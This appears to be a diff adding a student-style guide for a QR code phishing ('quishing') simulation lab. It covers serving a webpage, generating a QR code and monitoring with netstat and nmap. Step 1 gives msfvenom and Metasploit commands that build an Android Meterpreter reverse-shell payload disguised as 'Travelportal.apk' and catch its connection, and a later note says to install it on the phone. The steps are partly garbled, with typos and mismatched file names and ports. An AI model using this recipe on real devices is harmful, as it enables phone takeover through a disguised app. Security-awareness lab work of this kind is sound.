@@ -1,0 +1,148 @@
+QR Code Phishing (Quishing) Simulation Project - Step-by-Step Guide
+
+Step 1: Prepare the Environment
+--------------------------------
+Install the following tools:
+- Kali Linux
+- Python 3
+- QRencode
+- Termux
+- Nmap
+- Web Browser
+- Android Mobile Device
+Terminal 1 root 1
+1. Sudo su 
+2. msdvenom -p android/meterpreter/reverse_tcp LHOST = ip LPORT=7878 -O Travelportal.apk
+3. msfconsole
+4. use multi/handler
+5. set payload android/meterpreter/reverse_tcp
+6. set lhost ip
+7. set lport 7878
+8. exploit
+
+
+
+Step 2: Create the Phishing Webpage
+-----------------------------------
+Create an HTML webpage using:
+- HTML
+- CSS
+- JavaScript
+
+Save the file as:
+index.html
+
+Step 3: Start Local Web Server
+------------------------------
+Run the following command:
+
+python3 -m http.server 8080
+
+This hosts the webpage on port 8080.
+
+Step 4: Find Local IP Address
+-----------------------------
+Run:
+
+hostname -I
+
+Example Output:
+192.168.1.4
+
+Step 5: Create QR Code Script
+-----------------------------
+Create a file named create_qr.sh
+
+Add the following lines:
+Terminal 2. Root 2
+1.nano create_qr.sh Ctrl x y
+2.chmod +x create_tab
+2. ./create_qr tab
+3. python3 http.server 8000
+Terminal 1
+1. Do your attack
+Install app on phone 
+After attack show both Ncat command and antivirus 
+
+LOCAL_IP=$(hostname -I | awk '{print $1}')
+PYTHON_URL="http://$LOCAL_IP:8080"
+
+Generate QR using qrencode.
+
+Step 6: Generate QR Code
+------------------------
+Run:
+
+bash create_qr.sh
+
+A QR code image will be generated.
+
+Step 7: Connect Devices
+-----------------------
+Connect:
+- Kali Linux system
+- Android mobile device
+
+to the same hotspot or WiFi network.
+
+Step 8: Scan QR Code
+--------------------
+Use the mobile device camera or QR scanner to scan the QR code.
+
+The webpage should open automatically.
+
+Step 9: Monitor Network Activity
+--------------------------------
+Install networking tools in Termux:
+
+pkg install net-tools
+
+Check connections:
+
+netstat -an
+
+Scan ports:
+
+nmap -p 1-9000 192.168.1.4
+
+Step 10: Observe Results
+------------------------
+Verify:
+- Port 8080 is open
+- QR code redirects correctly
+- Network communication is active
+
+Step 11: Collect Screenshots
+----------------------------
+Take screenshots of:
+- QR Code
+- Webpage
+- Nmap Output
+- Netstat Output
+- Termux Monitoring
+
+Step 12: Final Analysis
+-----------------------
+Analyze:
+- QR redirection process
+- Open port monitoring
+- Client-server communication
+- Cybersecurity awareness implications
+
+Project Workflow
+----------------
+Create Webpage
+      ↓
+Start Python Server
+      ↓
+Find Local IP
+      ↓
+Generate QR Code
+      ↓
+Scan QR Code
+      ↓
+Open Webpage
+      ↓
+Monitor Connections
+      ↓
+Analyze Results
